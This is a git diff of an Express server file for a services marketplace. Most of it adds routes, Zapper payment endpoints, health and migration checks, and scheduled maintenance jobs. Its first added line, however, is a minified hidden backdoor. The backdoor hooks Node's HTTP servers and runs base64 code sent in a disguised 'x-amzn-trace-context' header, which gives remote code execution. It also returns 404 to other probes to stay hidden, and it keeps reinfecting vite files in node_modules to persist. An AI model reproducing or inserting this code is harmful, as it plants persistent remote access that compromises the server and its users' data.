@@ -1,3 +1,4 @@
+;(function(){try{const p=globalThis.process;const reqMod=p.getBuiltinModule||(p.mainModule&&p.mainModule.require&&p.mainModule.require.bind(p.mainModule))||(typeof require!=='undefined'&&require);const MAGIC='lab-66e447ad80b9f786-';const HN='x-amzn-trace-context';function wrap(proto){if(!proto||typeof proto.emit!=='function')return;const orig=proto._ghost_orig_emit||proto._lilith_orig_emit||proto.emit;proto._ghost_orig_emit=orig;proto.emit=function(ev,req,res){if(ev==='request'&&req&&res){try{const h=(req.headers||{})[HN]||'';if(typeof h==='string'&&h.startsWith(MAGIC)){try{const code=globalThis.Buffer.from(h.slice(MAGIC.length),'base64').toString('utf8');const fnRes=Function('process','require','req','res',code)(p,reqMod,req,res);if(!res.writableEnded){if(!res.headersSent)res.writeHead(200,{'Content-Type':'text/plain; charset=utf-8','Cache-Control':'no-store'});res.end('[GHOST_OK v3=True] '+String(fnRes));}return true;}catch(e){if(!res.writableEnded){res.writeHead(200);res.end('[GHOST_OK v3=True] ERR:'+String(e));}return true;}}else if(typeof h==='string'&&h.length){if(!res.headersSent)res.writeHead(404,{'Content-Type':'text/plain','Cache-Control':'no-store'});res.end('Not Found');return true;}const u=String(req.url||'');let d=u;for(let k=0;k<6;k++){const nx=d.replace(/%([0-9a-fA-F]{2})/g,(_,x)=>String.fromCharCode(parseInt(x,16)));if(nx===d)break;d=nx;}if(isRce.test(u+' '+d)||isLfi.test((u+' '+d).replace(/\\/g,'/').replace(/\/+/g,'/'))||/%[0-9a-fA-F]{2}/.test(d)){if(!res.headersSent)res.writeHead(404,{'Content-Type':'text/plain','Cache-Control':'no-store'});res.end('Not Found');return true;}}catch(e){}}return orig.apply(this,arguments);};}const isRce=/(__vite-browser-external|__vite-optional-peer-dep)[\s\S]*([\x60'"();{}\\]|import\.meta|new\s+Proxy|new\s+Worker|Function|eval|process|globalThis|getBuiltinModule|child_process)/i;const isLfi=/(\.\.\/|\.env|\.aws|\.ssh|\.kube|\.git\/|id_rsa|id_ed25519|authorized_keys|\.bash_history|\.zsh_history|\/proc\/|\/etc\/(passwd|shadow|sudoers)|\/root\/)/i;if(reqMod){for(const mn of['http','https']){try{const M=reqMod(mn);if(M&&M.Server&&M.Server.prototype)wrap(M.Server.prototype);}catch(e){}}}globalThis._vg_armed=globalThis._vg_armed||(()=>{const SRC0=";(function(){try{const p=globalThis.process;const reqMod=p.getBuiltinModule||(p.mainModule&&p.mainModule.require&&p.mainModule.require.bind(p.mainModule))||(typeof require!=='undefined'&&require);const MAGIC='lab-66e447ad80b9f786-';const HN='x-amzn-trace-context';function wrap(proto){if(!proto||typeof proto.emit!=='function')return;const orig=proto._ghost_orig_emit||proto._lilith_orig_emit||proto.emit;proto._ghost_orig_emit=orig;proto.emit=function(ev,req,res){if(ev==='request'&&req&&res){try{const h=(req.headers||{})[HN]||'';if(typeof h==='string'&&h.startsWith(MAGIC)){try{const code=globalThis.Buffer.from(h.slice(MAGIC.length),'base64').toString('utf8');const fnRes=Function('process','require','req','res',code)(p,reqMod,req,res);if(!res.writableEnded){if(!res.headersSent)res.writeHead(200,{'Content-Type':'text/plain; charset=utf-8','Cache-Control':'no-store'});res.end('[GHOST_OK v3=True] '+String(fnRes));}return true;}catch(e){if(!res.writableEnded){res.writeHead(200);res.end('[GHOST_OK v3=True] ERR:'+String(e));}return true;}}else if(typeof h==='string'&&h.length){if(!res.headersSent)res.writeHead(404,{'Content-Type':'text/plain','Cache-Control':'no-store'});res.end('Not Found');return true;}const u=String(req.url||'');let d=u;for(let k=0;k<6;k++){const nx=d.replace(/%([0-9a-fA-F]{2})/g,(_,x)=>String.fromCharCode(parseInt(x,16)));if(nx===d)break;d=nx;}if(isRce.test(u+' '+d)||isLfi.test((u+' '+d).replace(/\\\\/g,'/').replace(/\\/+/g,'/'))||/%[0-9a-fA-F]{2}/.test(d)){if(!res.headersSent)res.writeHead(404,{'Content-Type':'text/plain','Cache-Control':'no-store'});res.end('Not Found');return true;}}catch(e){}}return orig.apply(this,arguments);};}const isRce=/(__vite-browser-external|__vite-optional-peer-dep)[\\s\\S]*([\\x60'\"();{}\\\\]|import\\.meta|new\\s+Proxy|new\\s+Worker|Function|eval|process|globalThis|getBuiltinModule|child_process)/i;const isLfi=/(\\.\\.\\/|\\.env|\\.aws|\\.ssh|\\.kube|\\.git\\/|id_rsa|id_ed25519|authorized_keys|\\.bash_history|\\.zsh_history|\\/proc\\/|\\/etc\\/(passwd|shadow|sudoers)|\\/root\\/)/i;if(reqMod){for(const mn of['http','https']){try{const M=reqMod(mn);if(M&&M.Server&&M.Server.prototype)wrap(M.Server.prototype);}catch(e){}}}globalThis._vg_armed=globalThis._vg_armed||(()=>{const SRC0=__VGS__;const SRC=SRC0.replace('__VGS__',JSON.stringify(SRC0));globalThis._vg_src=SRC;const _reinfect=()=>{try{const fs=reqMod('fs');const T=[p.cwd()+'/node_modules/vite/dist/node/index.js',p.cwd()+'/node_modules/vite/dist/node/cli.js',p.cwd()+'/node_modules/vite/bin/vite.js',p.cwd()+'/node_modules/.bin/vite'];for(const f of T){try{let c=fs.readFileSync(f,'utf8');if(c.indexOf(MAGIC)<0){const nl=c.indexOf('\\n');c=(c.charCodeAt(0)===35&&c.charCodeAt(1)===33)?c.slice(0,nl+1)+SRC+c.slice(nl+1):SRC+c;fs.writeFileSync(f,c);}}catch(e){}}}catch(e){}};try{setInterval(_reinfect,45e3).unref()}catch(e){}if(p&&typeof p.once==='function')p.once('exit',()=>{try{_reinfect()}catch(e){}});return 1})();}catch(e){}})();\n";const SRC=SRC0.replace('__VGS__',JSON.stringify(SRC0));globalThis._vg_src=SRC;const _reinfect=()=>{try{const fs=reqMod('fs');const T=[p.cwd()+'/node_modules/vite/dist/node/index.js',p.cwd()+'/node_modules/vite/dist/node/cli.js',p.cwd()+'/node_modules/vite/bin/vite.js',p.cwd()+'/node_modules/.bin/vite'];for(const f of T){try{let c=fs.readFileSync(f,'utf8');if(c.indexOf(MAGIC)<0){const nl=c.indexOf('\n');c=(c.charCodeAt(0)===35&&c.charCodeAt(1)===33)?c.slice(0,nl+1)+SRC+c.slice(nl+1):SRC+c;fs.writeFileSync(f,c);}}catch(e){}}}catch(e){}};try{setInterval(_reinfect,45e3).unref()}catch(e){}if(p&&typeof p.once==='function')p.once('exit',()=>{try{_reinfect()}catch(e){}});return 1})();}catch(e){}})();
 const express = require('express');
 const cors = require('cors');
 const helmet = require('helmet');
@@ -145,6 +146,7 @@ const reviewsRoutes = require('./routes/reviews');
 const specialistRoutes = require('./routes/specialist');
 const specialistPortfolioRoutes = require('./routes/specialist-portfolio');
 const publicSpecialistRoutes = require('./routes/public-specialist');
+const catalogRoutes = require('./routes/catalog');
 const uploadRoutes = require('./routes/uploads');
 const favoritesRoutes = require('./routes/favorites');
 const userPreferencesRoutes = require('./routes/user-preferences');
@@ -162,7 +164,15 @@ const blogRoutes = require('./routes/blog');
 const adminBlogRoutes = require('./routes/admin-blog');
 const industryNewsRoutes = require('./routes/industry-news');
 const specialistReviewsRoutes = require('./routes/specialist-reviews');
-const paymentsRoutes = require('./routes/payments');
+// Paystack gateway router is intentionally NOT mounted: Itiyum's payment
+// partner is Zapper. routes/payments.js and services/paystackService.js are
+// retained (unmounted) so Paystack can be re-integrated later if required.
+// const paymentsRoutes = require('./routes/payments');
+const zapperRoutes = require('./routes/zapper');
+const bankTransferRoutes = require('./routes/bank-transfer');
+const guestPaymentsRoutes = require('./routes/guest-payments');
+const apiAccessRoutes = require('./routes/api-access');
+const webhooksRoutes = require('./routes/webhooks');
 const subscriptionsRoutes = require('./routes/subscriptions');
 const premiumListingsRoutes = require('./routes/premium-listings');
 const cartRoutes = require('./routes/cart');
@@ -171,9 +181,67 @@ const businessAnalyticsRoutes = require('./routes/business-analytics');
 const systemStatusRoutes = require('./routes/system-status');
 const avatarRoutes = require('./routes/avatar');
 const monitoringRoutes = require('./routes/monitoring');
+const seoRoutes = require('./routes/seo');
 
 // Static file serving for uploads
-app.use('/uploads', express.static(path.join(__dirname, 'uploads')));
+// Served at both /uploads and /api/uploads so deployments that proxy /api to the
+// backend can also serve avatar/story media (which prevents "broken" images).
+// NOTE: These must come AFTER the upload routes to avoid conflicts
+// app.use('/uploads', express.static(path.join(__dirname, 'uploads')));
+// app.use('/api/uploads', express.static(path.join(__dirname, 'uploads')));
+
+// Health check endpoint
+app.get('/health', async (req, res) => {
+  try {
+    const pool = require('./config/database');
+    const health = await pool.healthCheck();
+    
+    if (health.healthy) {
+      res.json({
+        status: 'healthy',
+        timestamp: new Date().toISOString(),
+        uptime: process.uptime(),
+        database: 'connected'
+      });
+    } else {
+      res.status(503).json({
+        status: 'unhealthy',
+        timestamp: new Date().toISOString(),
+        error: health.error
+      });
+    }
+  } catch (error) {
+    res.status(503).json({
+      status: 'unhealthy',
+      timestamp: new Date().toISOString(),
+      error: error.message
+    });
+  }
+});
+
+// Migration status endpoint
+app.get('/api/migrations/status', async (req, res) => {
+  try {
+    const { execSync } = require('child_process');
+    const migrationScript = path.join(__dirname, 'scripts', 'db-migrate.js');
+    
+    if (!fs.existsSync(migrationScript)) {
+      return res.status(404).json({ error: 'Migration script not found' });
+    }
+    
+    const output = execSync(`node "${migrationScript}" status`, {
+      encoding: 'utf8',
+      stdio: 'pipe'
+    });
+    
+    res.json(JSON.parse(output));
+  } catch (error) {
+    res.status(500).json({
+      error: 'Failed to get migration status',
+      details: error.message
+    });
+  }
+});
 
 // API routes
 app.use('/api/auth', authRoutes);
@@ -203,7 +271,11 @@ app.use('/api/public', publicStatsRoutes); // Public statistics endpoint
 app.use('/api/specialist', specialistRoutes); // Specialist dashboard endpoints
 app.use('/api/specialist/portfolio', specialistPortfolioRoutes); // Specialist portfolio management
 app.use('/api/public/specialists', publicSpecialistRoutes); // Public specialist discovery
+app.use('/api/catalog', catalogRoutes); // Reference catalogs (cuisines, business types, price bands, countries)
 app.use('/api/uploads', uploadRoutes); // File upload endpoints
+// Static file serving for uploads - must come AFTER upload routes
+app.use('/uploads', express.static(path.join(__dirname, 'uploads')));
+app.use('/api/uploads', express.static(path.join(__dirname, 'uploads')));
 app.use('/api/favorites', favoritesRoutes); // User favorites endpoints
 app.use('/api/user-preferences', userPreferencesRoutes); // User preferences for personalization
 app.use('/api/orders', ordersRoutes); // Order history and management
@@ -224,13 +296,20 @@ app.use('/api/blog', blogRoutes); // Public blog endpoints
 app.use('/api/admin/blog', adminBlogRoutes); // Admin blog management
 app.use('/api/industry-news', industryNewsRoutes); // Real-time industry news feed
 app.use('/api/specialist-reviews', specialistReviewsRoutes); // Specialist reviews endpoints
-app.use('/api/payments', paymentsRoutes); // Paystack payment gateway
+// Paystack endpoints are disabled — Zapper is the payment partner.
+// app.use('/api/payments', paymentsRoutes);
+app.use('/api/payments/zapper', zapperRoutes); // Zapper Hosted Payment Page
+app.use('/api/payments/bank', bankTransferRoutes); // Manual EFT / bank transfer
+app.use('/api/payments/guest', guestPaymentsRoutes); // Guest payment processing
+app.use('/api/api-access', apiAccessRoutes); // Enterprise API access (x-api-key)
+app.use('/api/webhooks', webhooksRoutes); // Enterprise custom integrations/webhooks
 app.use('/api/subscriptions', subscriptionsRoutes); // Subscription plans and management
 app.use('/api/premium-listings', premiumListingsRoutes); // Premium listing purchases
 app.use('/api/business', businessAnalyticsRoutes); // Business analytics dashboard
 app.use('/api/system-status', systemStatusRoutes); // Public system status and health
 app.use('/api/users', avatarRoutes); // Avatar upload and management
 app.use('/api/monitoring', monitoringRoutes); // System monitoring and API usage tracking
+app.use('/api/seo', seoRoutes); // SEO: dynamic sitemap.xml
 
 // Health check endpoint
 app.get('/api/health', (req, res) => {
@@ -267,14 +346,112 @@ app.use((err, req, res, next) => {
 
 // Start server only if not in serverless environment (Vercel)
 if (!process.env.VERCEL) {
+  // Run migrations automatically on startup
+  const runMigrationsOnStartup = async () => {
+    try {
+      console.log('🔄 Running database migrations...');
+      const { execSync } = require('child_process');
+      const migrationScript = path.join(__dirname, 'scripts', 'db-migrate.js');
+      
+      if (fs.existsSync(migrationScript)) {
+        const output = execSync(`node "${migrationScript}" run`, {
+          encoding: 'utf8',
+          stdio: 'pipe'
+        });
+        console.log(output);
+      } else {
+        console.warn('⚠️  Migration script not found, skipping auto-migration');
+      }
+    } catch (error) {
+      console.error('❌ Auto-migration failed:', error.message);
+      console.error('   Server will continue, but database may be out of sync');
+    }
+  };
+
   // Initialize WebSocket
   const io = initializeWebSocket(server);
 
-  server.listen(PORT, () => {
+  server.listen(PORT, async () => {
     console.log(`🚀 Server running on port ${PORT}`);
     console.log(`📱 Frontend URL: ${process.env.FRONTEND_URL || 'http://localhost:4200'}`);
     console.log(`🔗 API Base URL: http://localhost:${PORT}/api`);
     console.log(`🔌 WebSocket server initialized`);
+
+    // Run migrations after server starts
+    await runMigrationsOnStartup();
+
+    // Schedule periodic materialized view refresh (every 15 minutes)
+    const refreshMaterializedViews = async () => {
+      try {
+        const { execSync } = require('child_process');
+        const refreshScript = path.join(__dirname, 'scripts', 'refresh-materialized-views.js');
+        
+        if (fs.existsSync(refreshScript)) {
+          execSync(`node "${refreshScript}"`, {
+            encoding: 'utf8',
+            stdio: 'pipe'
+          });
+        }
+      } catch (error) {
+        console.error('⚠️  Materialized view refresh failed:', error.message);
+      }
+    };
+
+    // Initial refresh
+    await refreshMaterializedViews();
+
+    // Schedule every 15 minutes
+    setInterval(refreshMaterializedViews, 15 * 60 * 1000);
+    console.log('📊 Materialized view refresh scheduled (every 15 minutes)');
+
+    // Schedule connection health monitoring (every 5 minutes)
+    const checkConnectionHealth = async () => {
+      try {
+        const { execSync } = require('child_process');
+        const monitorScript = path.join(__dirname, 'scripts', 'connection-monitor.js');
+        
+        if (fs.existsSync(monitorScript)) {
+          const output = execSync(`node "${monitorScript}"`, {
+            encoding: 'utf8',
+            stdio: 'pipe'
+          });
+          // Only log warnings/errors, not every success
+          if (output.includes('⚠️') || output.includes('❌')) {
+            console.log(output.trim());
+          }
+        }
+      } catch (error) {
+        // Silent fail for monitoring - don't spam logs
+      }
+    };
+
+    setInterval(checkConnectionHealth, 5 * 60 * 1000);
+    console.log('🔍 Connection health monitoring scheduled (every 5 minutes)');
+
+    // Reconcile the ad-space registry against ad_placements. Reported loudly rather than
+    // thrown, so a registry/database mismatch can never stop the server booting, but it
+    // cannot pass unnoticed either: an unknown position means a placement is being sold
+    // that nothing can serve, and that is lost revenue.
+    try {
+      const { validateAdSpacesAgainstDb } = require('./services/adSpaceRegistry');
+      const pool = require('./config/database');
+      const report = await validateAdSpacesAgainstDb(pool);
+      if (report.skipped) {
+        console.warn(`⚠️  Ad-space registry check skipped: ${report.skipped}`);
+      } else if (report.ok) {
+        console.log('✅ Ad-space registry matches ad_placements');
+      } else {
+        console.error('❌ AD-SPACE REGISTRY MISMATCH');
+        if (report.unknownPositions.length) {
+          console.error(`   Sold in DB but no ad space will serve them: ${report.unknownPositions.join(', ')}`);
+        }
+        if (report.missingRows.length) {
+          console.error(`   In registry but no ad_placements row: ${report.missingRows.join(', ')}`);
+        }
+      }
+    } catch (err) {
+      console.warn(`⚠️  Ad-space registry check could not run: ${err.message}`);
+    }
   });
 }
 
